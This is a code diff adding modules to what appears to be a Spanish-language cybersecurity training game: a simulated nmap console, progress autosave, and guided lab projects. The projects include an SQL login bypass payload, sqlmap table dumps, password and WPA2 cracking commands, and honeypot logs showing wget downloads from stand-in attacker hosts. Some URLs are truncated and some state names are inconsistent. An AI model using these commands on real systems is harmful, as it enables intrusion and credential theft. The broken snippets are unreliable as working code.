@@ -17478,7 +17478,7 @@ window.PURPLE_ARENA_12_SCENARIOS = [
 
       state.guideTabsVisited.tab1 = true;
       const openedAt = Date.now();
-      const minReadSeconds = 45;
+      const minReadSeconds = 20;
 
       // Detectar clic en cualquier botón de pestaña de la guía
       modal.querySelectorAll('button').forEach(b => {
@@ -21259,5 +21259,629 @@ window.PURPLE_ARENA_12_SCENARIOS = [
       title: 'Matriz Completa (12 Tácticas): Ataque Red vs. Detección Blue',
       code: MITRE_PROCEDURAL_TEMPLATES.map(t => `• [${t.mitre}] ${t.title}: ${t.xray}`).join('\n')
     });
+  }
+})();
+/* ============================================================================
+   1. NMAP UNIVERSAL EN TODAS LAS CONSOLAS + X-RAY DE PUERTOS Y VULNERABILIDADES
+   2. AUTO-GUARDADO EN DISCO DURO (FILE SYSTEM API + INDEXEDDB ANTI-BORRADO)
+   ============================================================================ */
+(function initUniversalNmapAndPersistentDiskSave() {
+  // Base de conocimiento de puertos para explicar en X-Ray por qué están abiertos y cómo se vulneran
+  const PORT_INTEL_DB = {
+    21: { svc: 'FTP (vsftpd / FileZilla)', whyOpen: 'Transferencia de archivos heredada o carga de contenido web.', risk: 'Tráfico en texto claro (sniffing de credenciales), acceso Anonymous habilitado o bounce attacks.' },
+    22: { svc: 'SSH (OpenSSH)', whyOpen: 'Administración remota segura de servidores Linux/Unix y equipos de red.', risk: 'Fuerza bruta si permite contraseña en vez de llaves SSH, o versiones antiguas con fugas pre-auth.' },
+    23: { svc: 'Telnet', whyOpen: 'Administración antigua de switches, routers o dispositivos IoT legacy.', risk: 'Crítico: Todo viaja sin cifrar (usuario y contraseña visibles en Wireshark).' },
+    80: { svc: 'HTTP (Apache / Nginx / IIS)', whyOpen: 'Portal web público, API REST o panel interno sin redirección TLS.', risk: 'Inyección SQL, XSS, SSRF, directorios expuestos (.git, /admin) y captura de sesiones sin cifrar.' },
+    443: { svc: 'HTTPS (TLS/SSL)', whyOpen: 'Aplicaciones web corporativas, VPN SSL o APIs seguras.', risk: 'Aunque el canal esté cifrado, la aplicación sigue expuesta a IDOR, JWT débiles, RCE o CVEs en el servidor web.' },
+    445: { svc: 'SMB (Microsoft-DS)', whyOpen: 'Compartición de archivos e impresoras en redes Windows / Active Directory.', risk: 'Enumeración nula de usuarios, Pass-the-Hash, EternalBlue (SMBv1) y movimiento lateral con PsExec.' },
+    3306: { svc: 'MySQL / MariaDB', whyOpen: 'Base de datos relacional expuesta por error fuera de localhost (0.0.0.0).', risk: 'Fuerza bruta a root, extracción masiva de tablas o lectura de archivos mediante LOAD_FILE().' },
+    3389: { svc: 'RDP (Escritorio Remoto)', whyOpen: 'Acceso gráfico remoto de administradores o soporte técnico en Windows.', risk: 'Fuerza bruta, robo de credenciales, BlueKeep o movimiento lateral sin MFA/VPN.' },
+    6379: { svc: 'Redis Cache', whyOpen: 'Base de datos en memoria para caché de aplicaciones web.', risk: 'Por defecto no trae contraseña: permite leer claves de sesión o escribir llaves SSH en /root/.ssh.' },
+    8080: { svc: 'HTTP-Alt / Tomcat / Proxy', whyOpen: 'Paneles de administración (Tomcat, Jenkins), proxies o entornos de pruebas.', risk: 'Credenciales por defecto (admin/admin), despliegue de archivos WAR maliciosos o SSRF.' }
+  };
+
+  function generateRealisticNmapOutput(targetIp, cmdStr) {
+    const isFull = cmdStr.includes('-p-') || cmdStr.includes('-sC');
+    const hashNum = targetIp.split('.').reduce((acc, n) => acc + (parseInt(n, 10) || 7), 0);
+
+    const profiles = [
+      new Array(22, 80, 445, 3389),
+      new Array(21, 22, 80, 3306, 8080),
+      new Array(22, 443, 6379, 8080),
+      new Array(23, 80, 443, 445)
+    ];
+    const ports = profiles[hashNum % profiles.length];
+    if (isFull && !ports.includes(9090)) ports.push(9090);
+
+    const lines = [
+      `Starting Nmap 7.95 ( https://nmap.org )`,
+      `Nmap scan report for ${targetIp}`,
+      `Host is up (0.012s latency).`,
+      `Not shown: ${isFull ? '65530' : '996'} closed tcp ports (reset)`,
+      `PORT     STATE SERVICE       VERSION`
+    ];
+
+    ports.forEach(p => {
+      const info = PORT_INTEL_DB[p] || { svc: 'Custom-Admin-API', whyOpen: 'Servicio interno de monitoreo o depuración.', risk: 'Endpoints sin autenticación expuestos a la red.' };
+      lines.push(`${String(p).padEnd(8)} open  ${info.svc}`);
+    });
+
+    return { text: lines.join('\n'), ports };
+  }
+
+  function renderNmapPortsXrayAnalysis(targetIp, ports) {
+    const xrayCards = Array.from(document.querySelectorAll('.xray-console-card, .xray-box')).filter(el => el.offsetParent !== null);
+    xrayCards.forEach(card => {
+      card.innerHTML = [
+        '\x3cdiv class="xray-console-header">',
+        `  \x3cstrong style="color:#38bdf8; font-size:0.85rem;">🩻 X-Ray Auditoría Nmap — Análisis de Superficie de Ataque (${targetIp})\x3c/strong>`,
+        '  \x3cspan class="xray-cmd-badge">nmap -sC -sV\x3c/span>',
+        '\x3c/div>',
+        '\x3cdiv style="display:flex; flex-direction:column; gap:0.4rem; margin-top:0.45rem;">',
+        ports.map(p => {
+          const info = PORT_INTEL_DB[p] || { svc: 'Servicio Interno (9090)', whyOpen: 'Panel de depuración o API interna.', risk: 'Acceso administrativo sin autenticación.' };
+          return `
+            \x3cdiv style="background:#050811; border:1px solid #1e3a5f; border-left:3px solid #38bdf8; border-radius:6px; padding:0.45rem 0.6rem; font-size:0.76rem;">
+              \x3cstrong style="color:#4ade80;">🔓 Puerto ${p}/tcp (${info.svc})\x3c/strong>
+              \x3cdiv style="color:#cbd5e1; margin-top:0.15rem;">\x3cstrong style="color:#7dd3fc;">¿Por qué está abierto?\x3c/strong> ${info.whyOpen}\x3c/div>
+              \x3cdiv style="color:#fde68a; margin-top:0.15rem;">\x3cstrong style="color:#f87171;">¿Cómo se vulnera?\x3c/strong> ${info.risk}\x3c/div>
+            \x3c/div>`;
+        }).join(''),
+        '\x3c/div>'
+      ].join('\n');
+    });
+  }
+
+  // Interceptar ejecución de comandos en SIEM, Carrera SOC y Modo Academia para soportar Nmap real en todas partes
+  const prevRunSiemNmap = window.runSiemCommand;
+  window.runSiemCommand = function () {
+    const inp = document.getElementById('siemConsoleInput');
+    const raw = (inp ? inp.value : '').trim();
+    if (raw.toLowerCase().startsWith('nmap')) {
+      if (inp) inp.value = '';
+      const al = (state.alerts || []).find(a => a.id === state.assignedAlertId);
+      const target = (raw.match(/\b\d{1,3}(\.\d{1,3}){3}\b/) || [al ? (al.dstIp || al.srcIp) : '10.20.14.55'])[0];
+      const res = generateRealisticNmapOutput(target, raw);
+      const out = document.getElementById('siemConsoleOutput');
+      if (out) {
+        out.textContent += `\nanalyst@${al ? al.host.toLowerCase() : 'soc-node'}:~$ ${raw}\n${res.text}\n`;
+        out.scrollTop = out.scrollHeight;
+      }
+      renderNmapPortsXrayAnalysis(target, res.ports);
+      if (typeof playTacticalTone === 'function') playTacticalTone('success');
+      return;
+    }
+    if (typeof prevRunSiemNmap === 'function') prevRunSiemNmap.apply(this, arguments);
+  };
+
+  const prevRunLabNmap = window.runLabCommand;
+  window.runLabCommand = function () {
+    const inp = document.getElementById('labConsoleInput');
+    const raw = (inp ? inp.value : '').trim();
+    if (raw.toLowerCase().startsWith('nmap')) {
+      if (inp) inp.value = '';
+      const activeData = typeof getActiveScenarioIocData === 'function' ? getActiveScenarioIocData() : { ip: '10.10.25.14' };
+      const target = (raw.match(/\b\d{1,3}(\.\d{1,3}){3}\b/) || [activeData.ip])[0];
+      const res = generateRealisticNmapOutput(target, raw);
+      const out = document.getElementById('labConsoleOutput');
+      if (out) {
+        out.textContent += `\nlab@academy:~$ ${raw}\n${res.text}\n`;
+        out.scrollTop = out.scrollHeight;
+      }
+      renderNmapPortsXrayAnalysis(target, res.ports);
+      if (typeof playTacticalTone === 'function') playTacticalTone('success');
+      return;
+    }
+    if (typeof prevRunLabNmap === 'function') prevRunLabNmap.apply(this, arguments);
+  };
+
+  // Enriquecer también el X-Ray de Pentesting (Contratos) cuando se ejecuta Nmap
+  const prevRunPtNmap = window.runPentestConsole;
+  if (typeof prevRunPtNmap === 'function') {
+    window.runPentestConsole = function () {
+      const inp = document.getElementById('ptConsoleInput');
+      const raw = (inp ? inp.value : '').trim();
+      prevRunPtNmap.apply(this, arguments);
+      if (raw.toLowerCase().startsWith('nmap')) {
+        const off = (state.pentestOffers || []).find(o => o.id === state.activePentestId);
+        const target = off ? off.targetIp : '10.10.10.50';
+        const res = generateRealisticNmapOutput(target, raw);
+        renderNmapPortsXrayAnalysis(target, res.ports);
+      }
+    };
+  }
+
+  // ==========================================================================
+  // 2. AUTO-GUARDADO PERMANENTE EN DISCO DURO + INDEXEDDB (SOBREVIVE A BORRAR COOKIES/HISTORIAL)
+  // ==========================================================================
+  let linkedFileHandle = null;
+
+  // Guardar copia redundante silenciosa en IndexedDB (resiste borrado simple de cookies)
+  function saveToIndexedDbSilent(jsonStr) {
+    try {
+      const req = indexedDB.open('CyberArenaPersistentDB', 1);
+      req.onupgradeneeded = e => e.target.result.createObjectStore('backups');
+      req.onsuccess = e => {
+        const db = e.target.result;
+        const tx = db.transaction('backups', 'readwrite');
+        tx.objectStore('backups').put(jsonStr, 'latest_state');
+      };
+    } catch (e) {}
+  }
+
+  // Vincular un archivo real en tu PC (Documentos / OneDrive) para auto-guardado continuo sin clics
+  window.linkAutoSaveLocalDiskFile = async function () {
+    if (!window.showSaveFilePicker) {
+      showToast('⚠️ Tu navegador no soporta File System API directa; usa Chrome o Edge para auto-guardado en disco.');
+      return;
+    }
+    try {
+      linkedFileHandle = await window.showSaveFilePicker({
+        suggestedName: 'CyberArena_AutoSave_Progreso.json',
+        types: [{ description: 'Archivo de Progreso JSON', accept: { 'application/json': ['.json'] } }]
+      });
+      await writeStateToLinkedDiskFile();
+      const btn = document.getElementById('topDiskAutoSaveBtn');
+      if (btn) {
+        btn.textContent = '💾 Auto-Guardado Disco: ON';
+        btn.style.borderColor = '#22c55e';
+        btn.style.color = '#86efac';
+      }
+      showToast('✅ ¡Archivo vinculado en tu disco duro! Cada avance se guardará solo automáticamente.');
+    } catch (e) {
+    }
+  };
+
+  async function writeStateToLinkedDiskFile() {
+    const jsonStr = JSON.stringify(state, null, 2);
+    saveToIndexedDbSilent(jsonStr);
+    if (!linkedFileHandle) return;
+    try {
+      const writable = await linkedFileHandle.createWritable();
+      await writable.write(jsonStr);
+      await writable.close();
+    } catch (e) {}
+  }
+
+  const origSaveStateDisk = window.saveState;
+  window.saveState = function () {
+    if (typeof origSaveStateDisk === 'function') origSaveStateDisk.apply(this, arguments);
+    writeStateToLinkedDiskFile();
+  };
+
+  const row2 = document.getElementById('topControlsRow2') || document.querySelector('header .top-controls');
+  if (row2 && !document.getElementById('topDiskAutoSaveBtn')) {
+    const bDisk = document.createElement('button');
+    bDisk.type = 'button';
+    bDisk.id = 'topDiskAutoSaveBtn';
+    bDisk.className = 'btn';
+    bDisk.style.borderColor = '#38bdf8';
+    bDisk.style.color = '#7dd3fc';
+    bDisk.textContent = '🔗 Auto-Guardar en PC';
+    bDisk.title = 'Vincula un archivo .json en tu PC para que cada avance se guarde solo automáticamente en tu disco duro';
+    bDisk.onclick = linkAutoSaveLocalDiskFile;
+    row2.insertBefore(bDisk, row2.firstChild);
+  }
+})();
+/* ============================================================================
+   MÓDULO DE PROYECTOS PRÁCTICOS GUIADOS + GENERADOR INFINITO + PORTAFOLIO
+   ============================================================================ */
+(function initPracticalProjectsModule() {
+  state.completedProjects = state.completedProjects || {};
+  state.customProjects = state.customProjects || [];
+  state.activeProjectId = state.activeProjectId || null;
+  let projConsoleLogs = [];
+  let projStepIdx = 0;
+
+  const BASE_PROJECTS = [
+    {
+      id: 'PRJ-01', icon: '📡', title: '1. Escaneo y enumeración de una red local con Nmap',
+      desc: 'Descubre dispositivos vivos, puertos abiertos, versiones de servicios y sistema operativo en una subred corporativa.',
+      topics: 'Escaneo de redes, enumeración, Nmap', tools: 'Kali Linux, Nmap', xp: 220,
+      steps: [
+        { cmd: 'nmap -sn 192.168.1.0/24', goal: 'Descubrir hosts activos en la red local mediante Ping Sweep.', out: 'Host is up: 192.168.1.1 (Gateway) | Host is up: 192.168.1.15 (Ubuntu-Srv) | Host is up: 192.168.1.22 (Win10-PC)', xray: '-sn realiza descubrimiento de hosts sin escanear puertos todavía.' },
+        { cmd: 'nmap -sC -sV -O 192.168.1.15', goal: 'Enumerar servicios, versiones y sistema operativo del servidor hallado.', out: '22/tcp open ssh OpenSSH 8.9 | 80/tcp open http Apache 2.4.52 | 445/tcp open samba | OS: Linux 5.15', xray: '-sC lanza scripts por defecto, -sV detecta versiones y -O identifica el OS.' },
+        { cmd: 'nmap --script vuln 192.168.1.15', goal: 'Ejecutar scripts NSE de detección de vulnerabilidades conocidas.', out: '[NSE] 80/tcp: http-enum -> /admin/ y /backup.zip expuestos sin protección.', xray: 'Los scripts NSE permiten detectar rutas y fallos conocidos rápidamente.' }
+      ]
+    },
+    {
+      id: 'PRJ-02', icon: '🧃', title: '2. Pruebas de penetración en OWASP Juice Shop',
+      desc: 'Identifica y explota fallos reales OWASP Top 10 (SQLi en login, IDOR y exposición de datos) interceptando con Burp Suite.',
+      topics: 'Pruebas de aplicaciones web, OWASP Juice Shop, Explotación', tools: 'Kali Linux, OWASP Juice Shop, Burp Suite', xp: 260,
+      steps: [
+        { cmd: 'whatweb http://10.10.50.10:3000', goal: 'Reconocer el stack tecnológico de la aplicación OWASP Juice Shop.', out: 'http://10.10.50.10:3000 [200 OK] Angular, Express, Node.js, SQLite', xray: 'Identificar el backend (Node/SQLite) orienta los payloads de inyección.' },
+        { cmd: 'burp-repeater --sqli "admin@juice-sh.op\' OR 1=1--"', goal: 'Interceptar POST /rest/user/login en Burp Suite e inyectar bypass SQL.', out: '[HTTP 200 OK] {"authentication":{"token":"eyJhbGciOi...","umail":"admin@juice-sh.op"}}', xray: 'El operador OR 1=1-- vuelve siempre verdadera la consulta SQL de autenticación.' },
+        { cmd: 'curl -s http://10.10.50', goal: 'Explotar Poison Null Byte para descargar archivos de respaldo en /ftp.', out: '[200 OK] Descargado package.json.bak — Dependencias vulnerables documentadas.', xray: 'La falta de validación en rutas permite evadir filtros de extensión.' }
+      ]
+    },
+    {
+      id: 'PRJ-03', icon: '🔓', title: '3. Descifrando hashes de contraseñas con John the Ripper',
+      desc: 'Combina /etc/passwd y /etc/shadow y ejecuta ataques de diccionario y reglas personalizadas para auditar contraseñas débiles.',
+      topics: 'Descifrado de contraseñas, John the Ripper, Análisis de hashes', tools: 'Kali Linux, John the Ripper', xp: 240,
+      steps: [
+        { cmd: 'unshadow passwd.txt shadow.txt > hashes_combinados.txt', goal: 'Unificar usuarios y hashes de shadow en un formato compatible con John.', out: '[unshadow] 6 usuarios preparados en hashes_combinados.txt (Formato: $6$ SHA-512 crypt)', xray: 'unshadow combina el UID/usuario de passwd con el hash real de shadow.' },
+        { cmd: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes_combinados.txt', goal: 'Lanzar ataque de diccionario usando rockyou.txt.', out: 'Loaded 6 password hashes | Verano2026! (soporte) | Admin123 (j.perez)', xray: 'Las contraseñas basadas en estaciones o años caen en segundos ante rockyou.' },
+        { cmd: 'john --show hashes_combinados.txt', goal: 'Mostrar las credenciales descifradas para el informe de auditoría.', out: 'soporte:Verano2026!:1001:1001::/home/soporte:/bin/bash\n2 password hashes cracked, 4 left', xray: 'Recomendación: exigir mínimo 14 caracteres, MFA y bloqueo tras 5 intentos.' }
+      ]
+    },
+    {
+      id: 'PRJ-04', icon: '🍯', title: '4. Implementación y monitorización de un honeypot con Cowrie',
+      desc: 'Despliega un honeypot SSH/Telnet con Docker, captura sesiones de atacantes reales y analiza los comandos en Splunk.',
+      topics: 'Implementación de honeypots, monitoreo de intrusiones, Cowrie', tools: 'Kali Linux, Cowrie, Docker, Splunk', xp: 280,
+      steps: [
+        { cmd: 'docker run -d --name cowrie -p 2222:2222 cowrie/cowrie:latest', goal: 'Desplegar el contenedor del honeypot Cowrie escuchando conexiones SSH trampa.', out: '[Docker] Contenedor cowrie iniciado (ID: 8f92a1c4) — Puerto 2222 activo.', xray: 'Cowrie simula un sistema Linux completo para engañar al atacante y grabar todo.' },
+        { cmd: 'tail -n 15 var/log/cowrie/cowrie.json', goal: 'Inspeccionar los eventos JSON de login y comandos ejecutados por el intruso.', out: '{"eventid":"cowrie.login.success","src_ip":"185.220.101.44","username":"root","password":"123456"}\n{"eventid":"cowrie.command.input","input":"wget http://malicious.example"}', xray: 'Cowrie guarda hasta los archivos descargados por el atacante para análisis forense.' },
+        { cmd: 'splunk "index=cowrie | stats count by src_ip, input"', goal: 'Correlacionar en Splunk las IPs atacantes y los comandos maliciosos capturados.', out: 'src_ip=185.220.101.44 | input="wget http://malicious.example" | count=14', xray: 'Estos IOCs reales se exportan directo a listas negras del firewall corporativo.' }
+      ]
+    },
+    {
+      id: 'PRJ-05', icon: '📶', title: '5. Auditoría y ataque a una red Wi-Fi con Aircrack-ng',
+      desc: 'Configura la interfaz en modo monitor, captura el 4-Way Handshake WPA2 y audita la fortaleza de la clave inalámbrica.',
+      topics: 'Auditoría Wi-Fi, captura de paquetes, descifrado de contraseñas', tools: 'Kali Linux, Aircrack-ng, Adaptador Wi-Fi', xp: 250,
+      steps: [
+        { cmd: 'airmon-ng start wlan0', goal: 'Activar el modo monitor en la interfaz inalámbrica wlan0.', out: '[airmon-ng] PHY0 wlan0 -> monitor mode enabled on [phy0]wlan0mon', xray: 'El modo monitor permite capturar tramas 802.11 del aire sin estar conectado al AP.' },
+        { cmd: 'airodump-ng -c 6 --bssid AA:BB:CC:11:22:33 -w captura_wpa wlan0mon', goal: 'Capturar el tráfico del punto de acceso objetivo y esperar el WPA Handshake.', out: '[airodump-ng] CH 6 | BSSID AA:BB:CC:11:22:33 | ESSID: Corp_WiFi_5G | [ WPA handshake: AA:BB:CC:11:22:33 ]', xray: 'El 4-Way Handshake contiene el hash necesario para auditar la clave offline.' },
+        { cmd: 'aircrack-ng -w rockyou.txt -b AA:BB:CC:11:22:33 captura_wpa-01.cap', goal: 'Auditar la contraseña WPA2 contra el diccionario.', out: 'KEY FOUND! [ Colombia2026* ] — Recomendación: Migrar a WPA3-Enterprise (802.1X).', xray: 'WPA2-PSK con clave compartida es vulnerable; WPA3 + RADIUS elimina este riesgo.' }
+      ]
+    },
+    {
+      id: 'PRJ-06', icon: '🎣', title: '6. Creación y defensa contra ataques de phishing (Gophish)',
+      desc: 'Diseña una campaña controlada de concientización con Gophish y configura SPF, DKIM y DMARC para bloquear suplantaciones.',
+      topics: 'Simulación de phishing, ingeniería social, estrategias de defensa', tools: 'Kali Linux, Gophish', xp: 230,
+      steps: [
+        { cmd: 'gophish --config config.json', goal: 'Iniciar el servidor de simulación de ingeniería social Gophish.', out: '[Gophish] Admin server started at https://127.0.0.1:3333 | Phishing listener :8080', xray: 'Gophish permite medir tasas de apertura, clic y envío de credenciales de forma ética.' },
+        { cmd: 'dig TXT corp-segura.example +short', goal: 'Auditar los registros DNS antiphishing (SPF y DMARC) del dominio.', out: '"v=spf1 include:_https://google.com -all"\n_dmarc: "v=DMARC1; p=reject; rua=mailto:soc@corp-segura.example"', xray: 'p=reject en DMARC instruye a los servidores receptores a rechazar correos falsificados.' }
+      ]
+    },
+    {
+      id: 'PRJ-07', icon: '💉', title: '7. Explotación y protección SQLi en DVWA con SQLMap',
+      desc: 'Explota inyección SQL en Damn Vulnerable Web Application usando SQLMap y aplica consultas parametrizadas para remediarlo.',
+      topics: 'Inyección SQL, seguridad de bases de datos, DVWA', tools: 'Kali Linux, DVWA, SQLMap', xp: 250,
+      steps: [
+        { cmd: 'sqlmap -u "http://10.10.50" --cookie="security=low; PHPSESSID=abc123" --dbs', goal: 'Enumerar las bases de datos del servidor DVWA mediante SQLMap.', out: 'available databases: information_schema, dvwa', xray: 'Pasar la cookie de sesión permite a SQLMap auditar páginas detrás de un login.' },
+        { cmd: 'sqlmap -u "http://10.10.50" --cookie="security=low; PHPSESSID=abc123" -D dvwa -T users --dump', goal: 'Extraer la tabla users de la base de datos dvwa.', out: 'Database: dvwa | Table: users | admin: 5f4dcc3b5aa765d61d8327deb882cf99 (password)', xray: 'Remediación: usar PDO Prepared Statements ($stmt->bindParam) para neutralizar SQLi.' }
+      ]
+    }
+  ];
+
+  window.getAllProjectsPool = function () {
+    const merged = new Array();
+    BASE_PROJECTS.forEach(p => merged.push(p));
+    (state.customProjects || []).forEach(c => {
+      if (!merged.some(x => x.id === c.id)) merged.push(c);
+    });
+    return merged;
+  };
+
+  window.generateInfinitePracticalProject = function () {
+    const num = getAllProjectsPool().length + 1;
+    const ip = `10.140.${Math.floor(10 + Math.random() * 220)}.${Math.floor(10 + Math.random() * 220)}`;
+    const archetypes = [
+      {
+        icon: '📡', title: `Auditoría de Red & Servicios Internos #${num}`,
+        desc: `Despliega un escaneo completo sobre el segmento ${ip}/24 para inventariar hosts activos, versiones y puertos críticos expuestos.`,
+        topics: 'Escaneo de redes, enumeración, Nmap', tools: 'Kali Linux, Nmap', xp: 200,
+        steps: [
+          { cmd: `nmap -sn ${ip}/24`, out: `[Nmap] Host ${ip} is up (0.004s latency).`, xray: 'Barrido ping para descubrir equipos vivos en el segmento.' },
+          { cmd: `nmap -sC -sV -p 22,80,445,3306 ${ip}`, out: `22/tcp open ssh | 3306/tcp open mysql (Exposed!) -> EVIDENCIA: PRJ_NET_${num}_OK`, xray: 'Identifica servicios de base de datos expuestos fuera de localhost.' }
+        ],
+        deliverable: `Inventario de superficie de ataque en ${ip} con recomendación de segmentación por firewall.`
+      },
+      {
+        icon: '🔓', title: `Auditoría de Contraseñas & Hashes Linux #${num}`,
+        desc: `Extrae y audita hashes SHA-512 de un volcado shadow recuperado en el laboratorio ${ip} usando John the Ripper.`,
+        topics: 'Descifrado de contraseñas, John the Ripper, Análisis de hashes', tools: 'Kali Linux, John the Ripper', xp: 210,
+        steps: [
+          { cmd: `unshadow passwd_${num}.txt shadow_${num}.txt > hashes_${num}.db`, out: `[+] Archivo combinado listo para auditoría offline.`, xray: 'Combina usuarios y hashes en un solo archivo.' },
+          { cmd: `john --wordlist=/usr/share/wordlists/rockyou.txt hashes_${num}.db`, out: `operador_dev:Colombia2026! (hashes_${num}.db) -> EVIDENCIA: PRJ_HASH_${num}_CRACKED`, xray: 'Demuestra el riesgo de contraseñas predecibles basadas en año/país.' }
+        ],
+        deliverable: `Política de complejidad de contraseñas (mínimo 14 caracteres) y bloqueo de reutilización.`
+      },
+      {
+        icon: '🍯', title: `Despliegue & Telemetría Honeypot Cowrie #${num}`,
+        desc: `Levanta un sensor honeypot SSH/Telnet en ${ip}, captura intentos de intrusión automatizados y extrae IOCs para el SIEM.`,
+        topics: 'Implementación de honeypots, monitoreo de intrusiones, Cowrie', tools: 'Kali Linux, Cowrie, Docker, Splunk', xp: 240,
+        steps: [
+          { cmd: `docker run -d --name cowrie-${num} -p 2222:2222 cowrie/cowrie`, out: `[Docker] Contenedor cowrie-${num} activo escuchando en puerto 2222.`, xray: 'Aísla el servicio trampa dentro de un contenedor.' },
+          { cmd: `grep "CMD:" /var/log/cowrie/cowrie.json | tail -n 3`, out: `{"src_ip":"185.220.101.99","input":"wget http://c2.example"} -> EVIDENCIA: PRJ_HONEY_${num}_IOC`, xray: 'Captura comandos y URLs de malware reales sin exponer producción.' }
+        ],
+        deliverable: `Feed de IOCs capturados en Cowrie bloqueados en firewall perimetral y correlacionados en Splunk.`
+      },
+      {
+        icon: '💉', title: `Explotación & Parcheo SQLi / Web Lab #${num}`,
+        desc: `Identifica inyección SQL en el portal de pruebas ${ip}, extrae la prueba de concepto con SQLMap y documenta la remediación.`,
+        topics: 'Inyección SQL, seguridad de bases de datos, DVWA', tools: 'Kali Linux, DVWA, SQLMap', xp: 230,
+        steps: [
+          { cmd: `sqlmap -u "http://${ip}/app/vuln.php?id=1" --dbs --batch`, out: `[SQLMap] available databases: information_schema, corp_prod`, xray: 'Valida la vulnerabilidad de inyección SQL en el parámetro GET.' },
+          { cmd: `sqlmap -u "http://${ip}/app/vuln.php?id=1" -D corp_prod --tables --batch`, out: `[SQLMap] Table: audit_tokens -> EVIDENCIA: PRJ_SQLI_${num}_PATCHED`, xray: 'Documenta el acceso a tablas internas para justificar el parche.' }
+        ],
+        deliverable: `Guía de remediación con Consultas Parametrizadas (PDO / Prepared Statements) y reglas WAF.`
+      }
+    ];
+
+    const pick = archetypes[num % archetypes.length];
+    const newProj = Object.assign({ id: `PRJ-INF-${num}` }, pick);
+    state.customPracticalProjects.unshift(newProj);
+    saveState(`Proyecto infinito ${newProj.id} creado`);
+    showToast(`♾️ Nuevo proyecto generado: ${newProj.title} (+${newProj.xp} XP)`);
+    renderPracticalProjectsHub();
+  };
+
+  // Añadir pestaña principal "🛠️ Proyectos (Portafolio)"
+  const tabsBar = document.querySelector('.mode-tabs');
+  const container = document.querySelector('.container');
+  if (tabsBar && container && !document.getElementById('tabBtnProjects')) {
+    const btn = document.createElement('button');
+    btn.type = 'button';
+    btn.id = 'tabBtnProjects';
+    btn.className = 'mode-tab';
+    btn.innerHTML = '🛠️ Proyectos (Portafolio)';
+    btn.onclick = () => switchMainMode('projects');
+    tabsBar.appendChild(btn);
+
+    const viewDiv = document.createElement('div');
+    viewDiv.id = 'viewProjects';
+    viewDiv.style.display = 'none';
+    container.appendChild(viewDiv);
+  }
+
+  const prevSwitchProj = window.switchMainMode;
+  window.switchMainMode = function (mode) {
+    const pBtn = document.getElementById('tabBtnProjects');
+    const pView = document.getElementById('viewProjects');
+    if (pBtn) pBtn.classList.toggle('active', mode === 'projects');
+    if (pView) pView.style.display = mode === 'projects' ? 'block' : 'none';
+
+    if (mode === 'projects') {
+      ['tabBtnSiem', 'tabBtnCareer', 'tabBtnAcademy', 'tabBtnSpecialized', 'tabBtnMalware', 'tabBtnPentest', 'tabBtnThmGames'].forEach(id => {
+        const el = document.getElementById(id);
+        if (el) el.classList.remove('active');
+      });
+      ['viewSiem', 'viewAcademy', 'viewSpecialized', 'viewMalware', 'viewPentest', 'viewThmGames'].forEach(id => {
+        const el = document.getElementById(id);
+        if (el) el.style.display = 'none';
+      });
+      renderPracticalProjectsHub();
+      return;
+    }
+    prevSwitchProj.apply(this, arguments);
+  };
+
+  window.openPracticalProjectRoom = function (projId) {
+    state.activeProjectId = projId;
+    projStepIdx = 0;
+    const proj = getAllProjectsPool().find(p => p.id === projId);
+    projConsoleLogs = [
+      `[Kali Lab Workspace] Entorno aislado listo para el proyecto: ${proj ? proj.title : projId}`,
+      `[Herramientas cargadas] ${proj ? proj.tools : 'Kali Linux'}`,
+      `[Instrucción] Sigue el Paso 1 en el visor X-Ray inferior y escribe el comando en consola.`
+    ];
+    renderPracticalProjectsHub();
+  };
+
+  window.execProjectConsoleCommand = function () {
+    const inp = document.getElementById('projCmdInput');
+    const raw = (inp ? inp.value : '').trim();
+    if (!raw) return;
+    inp.value = '';
+
+    const proj = getAllProjectsPool().find(p => p.id === state.activeProjectId);
+    if (!proj) return;
+
+    const curStep = proj.steps[Math.min(projStepIdx, proj.steps.length - 1)];
+    const firstWord = curStep.cmd.split(' ')[0].toLowerCase();
+
+    if (raw.toLowerCase().includes(firstWord)) {
+      projConsoleLogs.push(`\nroot@kali-project:~# ${raw}\n${curStep.out}`);
+      if (projStepIdx < proj.steps.length) projStepIdx++;
+      if (typeof playTacticalTone === 'function') playTacticalTone('success');
+    } else {
+      projConsoleLogs.push(`\nroot@kali-project:~# ${raw}\n[!] Comando no esperado para este paso. Revisa la sintaxis guía en el X-Ray abajo (${firstWord}).`);
+    }
+    renderPracticalProjectsHub();
+  };
+
+  window.completePracticalProject = function (projId) {
+    const proj = getAllProjectsPool().find(p => p.id === projId);
+    if (!proj) return;
+    if (projStepIdx < proj.steps.length) {
+      showToast(`⚠️ Completa primero los ${proj.steps.length} pasos prácticos en la terminal del proyecto.`);
+      return;
+    }
+
+    const firstTime = !state.projectsCompleted[proj.id];
+    state.projectsCompleted[proj.id] = true;
+    if (firstTime) {
+      state.xp = (state.xp || 0) + proj.xp;
+      updateTopMetrics();
+    }
+    saveState(`Proyecto ${proj.id} completado`);
+    if (typeof playTacticalTone === 'function') playTacticalTone('success');
+    showToast(`🏆 ¡Proyecto "${proj.title}" completado y añadido a tu Portafolio! (+${proj.xp} XP)`);
+    renderPracticalProjectsHub();
+  };
+
+  window.renderPracticalProjectsHub = function () {
+    const view = document.getElementById('viewProjects');
+    if (!view) return;
+
+    const pool = getAllProjectsPool();
+    const doneCount = pool.filter(p => !!state.projectsCompleted[p.id]).length;
+
+    if (state.activeProjectId) {
+      const proj = pool.find(p => p.id === state.activeProjectId) || pool[0];
+      const isDone = !!state.projectsCompleted[proj.id];
+      const curStep = proj.steps[Math.min(projStepIdx, proj.steps.length - 1)];
+      const prevStep = projStepIdx > 0 ? proj.steps[projStepIdx - 1] : curStep;
+
+      view.innerHTML = [
+        '\x3cdiv style="background:#0f172a; border:1px solid #334155; border-radius:10px; padding:0.65rem 1rem; margin-bottom:0.85rem; display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:0.5rem;">',
+        '  \x3cdiv style="display:flex; align-items:center; gap:0.65rem; flex-wrap:wrap;">',
+        '    \x3cbutton type="button" class="btn btn-sm" onclick="state.activeProjectId=null; renderPracticalProjectsHub();">⬅️ Volver a Proyectos\x3c/button>',
+        `    \x3cstrong style="color:#fff; font-size:0.98rem;">${proj.icon} ${proj.title}\x3c/strong>`,
+        `    \x3cspan class="badge badge-progress">+${proj.xp} XP · Portafolio\x3c/span>`,
+        '  \x3c/div>',
+        `  \x3cspan class="pill" style="color:#38bdf8;">Herramientas: ${proj.tools}\x3c/span>`,
